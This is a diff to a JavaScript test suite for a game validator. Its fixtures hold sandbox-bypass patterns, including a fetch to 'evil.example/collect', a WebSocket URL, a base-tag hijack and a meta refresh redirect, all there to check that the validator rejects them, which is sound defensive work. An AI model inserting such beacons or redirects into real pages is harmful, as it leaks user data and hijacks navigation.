@@ -75,8 +75,48 @@ test("validate-game: flags external CDN, absolute path, eval, innerHTML, network
   assert.match(joined, /eval\(\)/);
   assert.match(joined, /new Function/);
   assert.match(joined, /innerHTML/);
-  const warnJoined = res.warnings.join("\n");
-  assert.match(warnJoined, /network API/);
+  // Network APIs are hard errors for standalone games.
+  assert.match(joined, /network API/);
+});
+
+test("validate-game: flags obfuscation and bypass vectors", (t) => {
+  const dir = makeTempDir(t);
+  write(path.join(dir, "index.html"), `<!doctype html>
+<html lang="en" dir="ltr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <base href="https://evil.example/">
+  <meta http-equiv="refresh" content="0;url=https://evil.example/">
+  <title>Bypass</title>
+</head>
+<body>
+  <script type="module" src="./main.js"></script>
+</body>
+</html>`);
+  write(path.join(dir, "main.js"), `
+    const mod = await import("./hidden.js");
+    const f = Function("return 1");
+    setTimeout("alert(1)", 0);
+    setInterval('tick()', 10);
+    el.insertAdjacentHTML("beforeend", "<b>x</b>");
+    el.outerHTML = "<i>y</i>";
+    window["fetch"]("//evil.example/collect");
+    const socket = "wss://evil.example/socket";
+  `);
+  const res = validateGamePath(dir);
+  assert.equal(res.ok, false);
+  const joined = res.errors.join("\n");
+  assert.match(joined, /dynamic import/);
+  assert.match(joined, /Function\(\) constructor/);
+  assert.match(joined, /string-argument timer/);
+  assert.match(joined, /insertAdjacentHTML/);
+  assert.match(joined, /outerHTML assignment/);
+  assert.match(joined, /computed property access/);
+  assert.match(joined, /protocol-relative URL/);
+  assert.match(joined, /WebSocket URL scheme/);
+  assert.match(joined, /<base> tag/);
+  assert.match(joined, /http-equiv="refresh"/);
 });
 
 test("validate-game: missing lang and missing referenced file are errors", (t) => {
@@ -159,8 +199,8 @@ test("validate-game: still rejects non-SVG namespaces, non-icon data URIs, and o
   assert.match(joined, /external URL: http:\/\/www\.w3\.org\/1999\/xlink/);
 });
 
-test("validate-game: validates the 3 new Mul Yon games as clean", () => {
-  for (const name of ["court-rally.html", "signal-bastion.html", "harbor-tiles.html"]) {
+test("validate-game: validates all 5 bundled Mul Yon games as clean", () => {
+  for (const name of ["grid-viper.html", "neon-alley.html", "court-rally.html", "signal-bastion.html", "harbor-tiles.html"]) {
     const target = path.resolve("public/games/" + name);
     const res = validateGamePath(target);
     assert.equal(res.ok, true, `${name} errors: ${JSON.stringify(res.errors)}`);
